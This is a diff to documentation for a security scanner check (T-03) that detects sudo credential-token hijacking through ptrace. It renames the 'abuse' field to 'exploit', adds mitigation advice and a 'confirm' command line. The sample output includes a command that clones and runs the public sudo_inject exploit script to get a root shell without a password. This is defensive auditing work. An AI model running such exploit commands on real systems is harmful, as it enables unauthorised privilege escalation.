@@ -2,10 +2,6 @@
 
 ATT&CK: T1548.003. Package: `checks/pkg/sudotoken` (entry point `sudotoken.Check` -> `scan`).
 
-This check replaces the old "writable sudo configuration" T-03, which reported an impact
-sudo never allows: sudo refuses to parse a sudoers file that is group/world-writable or
-not owned by uid 0, so a "writable sudoers" finding never led to root.
-
 ## The vector
 
 sudo caches a credential ("token") for a short window after a successful authentication
@@ -86,7 +82,9 @@ token):
       severity: HIGH
       effect: if any of this user's shells holds a live sudo token (they ran sudo within timestamp_timeout), inject into it to run sudo as root without their password
       who:    the current user -> root
-      abuse:  git clone https://github.com/nongiach/sudo_inject && cd sudo_inject && bash exploit.sh   # needs gdb (sudo apt-get install -y gdb) and a live token in one of your shells; then: sudo -i
+      abuse:  set Defaults timestamp_timeout=0 and tty_tickets; raise kernel.yama.ptrace_scope
+      confirm:  id; cat /proc/sys/kernel/yama/ptrace_scope   # admin group present, and 0 means ptrace of same-user shells is allowed
+      exploit:  git clone https://github.com/nongiach/sudo_inject && cd sudo_inject && bash exploit.sh   # needs gdb (sudo apt-get install -y gdb) and a live token in one of your shells; then: sudo -i
 ```
 
 Summary line:
@@ -102,7 +100,8 @@ Confirmed findings:
   T-03 /proc/sys/kernel/yama/ptrace_scope the current user is in sudo-capable group sudo, and ptrace_scope is 0 (a process may ptrace other processes of the same user) (note: ubuntu ships ptrace_scope=1 by default, so it was lowered on this host) -> if any of this user's shells holds a live sudo token (they ran sudo within timestamp_timeout), inject into it to run sudo as root without their password
   T-03 severity: HIGH
   T-03 who:     the current user -> root
-  T-03 abuse:   git clone https://github.com/nongiach/sudo_inject && cd sudo_inject && bash exploit.sh   # needs gdb (sudo apt-get install -y gdb) and a live token in one of your shells; then: sudo -i
+  T-03 abuse:   set Defaults timestamp_timeout=0 and tty_tickets; raise kernel.yama.ptrace_scope
+  T-03 exploit:  git clone https://github.com/nongiach/sudo_inject && cd sudo_inject && bash exploit.sh   # needs gdb (sudo apt-get install -y gdb) and a live token in one of your shells; then: sudo -i
        see docs/T-03-sudo-token-hijack.md
 ```
 
@@ -111,7 +110,7 @@ Variants:
 - **Live token** (`sudo -n -v` succeeds): evidence `a sudo credential is cached for this
   session ('sudo -n -v' succeeded), and ...`, severity `CRITICAL`, effect `run 'sudo -i'
   now for a root shell with no password; ptrace of same-user shells also exposes any
-  other cached token`, abuse `sudo -i   # token already cached for this session`.
+  other cached token`, exploit `sudo -i   # token already cached for this session`.
 - **Root audit**: actor `sudoers (<name>, ...)`, evidence `<scope evidence>, so any
   process can ptrace other processes of the same user[; <amplifier>][; sudo currently
   holds cached-credential files for: <names>]`, effect `a co-process run by a sudoer who
@@ -145,6 +144,11 @@ This check never returns `probe.Unavailable`: a missing Yama file is read as
 which is clean. So there is no `[error]` line and no `error` summary status for T-03.
 
 ## Confirm by hand
+
+The scanner prints a per-finding `confirm:` line: `sudo -n -v && echo 'token cached'` when a
+token is already cached for this session, or `id; cat /proc/sys/kernel/yama/ptrace_scope` for
+the admin-group case (the group is present, and `0` means ptrace of same-user shells is allowed).
+
 
 - `cat /proc/sys/kernel/yama/ptrace_scope` (0 or absent = exposed).
 - `id` (sudo/wheel/admin membership).
